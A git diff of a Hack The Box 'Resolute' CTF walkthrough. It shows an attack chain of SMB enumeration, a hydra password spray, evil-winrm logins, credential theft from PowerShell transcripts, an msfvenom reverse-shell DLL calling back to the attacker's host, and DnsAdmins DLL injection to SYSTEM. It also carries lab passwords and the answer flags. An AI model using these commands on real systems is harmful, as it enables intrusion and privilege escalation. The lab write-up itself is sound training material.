@@ -50,7 +50,8 @@ Resolute is a Windows Active Directory box. Anonymous enumeration with `enum4lin
 nmap -sC -sV -sS -A -T5 -p- -Pn 10.129.96.155
 ```
 
-![Nmap Scan Results](screenshots/01_nmap_scan.png)
+<img width="1124" height="586" alt="image" src="https://github.com/user-attachments/assets/cb6098bc-283e-48c0-8730-6c42b97b65bf" />
+
 
 ### Results
 
@@ -75,7 +76,10 @@ With SMB exposed, `enum4linux` was run to pull domain users, groups, and account
 enum4linux -a 10.129.96.155
 ```
 
-![enum4linux Output](screenshots/02_enum4linux.png)
+<img width="488" height="115" alt="image" src="https://github.com/user-attachments/assets/4622c260-847f-4804-a2e6-ad84ab29d31a" />
+<img width="345" height="523" alt="image" src="https://github.com/user-attachments/assets/73d3968b-8e3d-4450-9302-69df5428d0b1" />
+
+
 
 **Key findings:**
 - A full list of domain users was recovered (melanie, ryan, marko, and many others).
@@ -97,7 +101,8 @@ The leaked password `Welcome123!` was sprayed across the recovered user list ove
 hydra -L newuser.txt -p 'Welcome123!' 10.129.96.155 smb
 ```
 
-![Hydra Password Spray](screenshots/03_hydra_spray.png)
+<img width="1405" height="257" alt="image" src="https://github.com/user-attachments/assets/b0273232-6201-4206-828a-1c59937cb576" />
+
 
 **Valid credentials recovered:**
 
@@ -117,7 +122,8 @@ The credentials were replayed over WinRM for an interactive shell.
 evil-winrm -i 10.129.96.155 -u melanie -p 'Welcome123!'
 ```
 
-![Evil-WinRM as melanie](screenshots/04_evilwinrm_melanie.png)
+<img width="1221" height="251" alt="image" src="https://github.com/user-attachments/assets/f66e1a96-591d-4cf9-aa99-4ff6a6ae9aaf" />
+
 
 ### User Flag
 
@@ -125,10 +131,11 @@ evil-winrm -i 10.129.96.155 -u melanie -p 'Welcome123!'
 C:\Users\melanie\Desktop> type user.txt
 ```
 
-![User Flag](screenshots/05_user_txt.png)
+<img width="584" height="236" alt="image" src="https://github.com/user-attachments/assets/7bdb98f7-181e-4b9b-b15c-ebe88fd00b15" />
+
 
 ```
-user.txt: <paste value from your screenshot>
+user.txt: 48d5cbdc81ac016770187c1c052fc3b7
 ```
 
 > **Note:** the `user.txt` value was in an image in the source notes — drop the exact string from your own screenshot here before publishing.
@@ -144,7 +151,8 @@ C:\> cd C:\PSTranscripts
 # -> date-named subdirectory -> PowerShell_transcript.*.txt
 ```
 
-![PSTranscripts Directory](screenshots/06_pstranscripts.png)
+<img width="709" height="294" alt="image" src="https://github.com/user-attachments/assets/3c512a7c-d8c3-47d0-9b56-4e562775988d" />
+
 
 Reading the transcript line by line revealed a command where another user's credentials were passed in cleartext:
 
@@ -152,7 +160,11 @@ Reading the transcript line by line revealed a command where another user's cred
 ryan : Serv3r4Admin4cc123!
 ```
 
-![Transcript Credentials](screenshots/07_transcript_creds.png)
+<img width="1032" height="417" alt="image" src="https://github.com/user-attachments/assets/87996695-d109-4f3a-8c73-6345b4d8f10a" />
+<img width="1082" height="126" alt="image" src="https://github.com/user-attachments/assets/af9e5408-7a36-486c-b4fc-e1233f14c6b8" />
+<img width="1106" height="221" alt="image" src="https://github.com/user-attachments/assets/98e031dc-f56f-4ba7-a10b-836b5c7af805" />
+
+
 
 The credentials were replayed over WinRM to pivot to **ryan**:
 
@@ -160,7 +172,8 @@ The credentials were replayed over WinRM to pivot to **ryan**:
 evil-winrm -i 10.129.96.155 -u ryan -p 'Serv3r4Admin4cc123!'
 ```
 
-![Evil-WinRM as ryan](screenshots/08_evilwinrm_ryan.png)
+<img width="1136" height="238" alt="image" src="https://github.com/user-attachments/assets/018b4a64-dc06-43b6-96fc-758a341b9048" />
+
 
 > **🎯 Finding:** PowerShell transcripts and logs frequently capture secrets passed as command-line arguments. They are a prime post-foothold hunting ground.
 
@@ -180,7 +193,8 @@ whoami /groups    # -> MEGABANK\DnsAdmins
 msfvenom -p windows/x64/shell_reverse_tcp LHOST=10.10.16.8 LPORT=4444 -f dll > exp.dll
 ```
 
-![msfvenom DLL Payload](screenshots/09_msfvenom_dll.png)
+<img width="808" height="582" alt="image" src="https://github.com/user-attachments/assets/7cd94af2-50b1-468b-aad4-4d4ced7e43a3" />
+
 
 ### Step 2 — Serve the DLL & Start a Listener
 
@@ -201,11 +215,13 @@ sc.exe stop dns
 sc.exe start dns
 ```
 
-![dnscmd DLL Registration](screenshots/10_dnscmd.png)
+<img width="1684" height="448" alt="image" src="https://github.com/user-attachments/assets/662c50b9-6e32-462a-82b2-e8ce8fcf02b5" />
+
 
 ### SYSTEM Shell Received
 
-![SYSTEM Shell](screenshots/11_system_shell.png)
+<img width="566" height="266" alt="image" src="https://github.com/user-attachments/assets/8760606e-ddd9-4826-955a-38cce235d246" />
+
 
 ```
 connect to [10.10.16.8] from (UNKNOWN) [10.129.96.155]
@@ -223,12 +239,13 @@ nt authority\system
 C:\Users\Administrator\Desktop> type root.txt
 ```
 
-![Root Flag](screenshots/12_root_txt.png)
+<img width="701" height="272" alt="image" src="https://github.com/user-attachments/assets/19fa4c55-e0ae-46f0-9405-44e6e2f7b58f" />
+
 
 | Flag | Location | Value |
 |------|----------|-------|
-| **user.txt** | `C:\Users\melanie\Desktop\user.txt` | *(paste from your screenshot)* |
-| **root.txt** | `C:\Users\Administrator\Desktop\root.txt` | *(paste from your screenshot)* |
+| **user.txt** | `C:\Users\melanie\Desktop\user.txt` | *(48d5cbdc81ac016770187c1c052fc3b7)* |
+| **root.txt** | `C:\Users\Administrator\Desktop\root.txt` | *(4dc83bb2a6ff2bee5656c4c7c7c6fe6c)* |
 
 > **Note:** both flag values were embedded as images in the source notes — fill them in from your own captures before publishing.
 
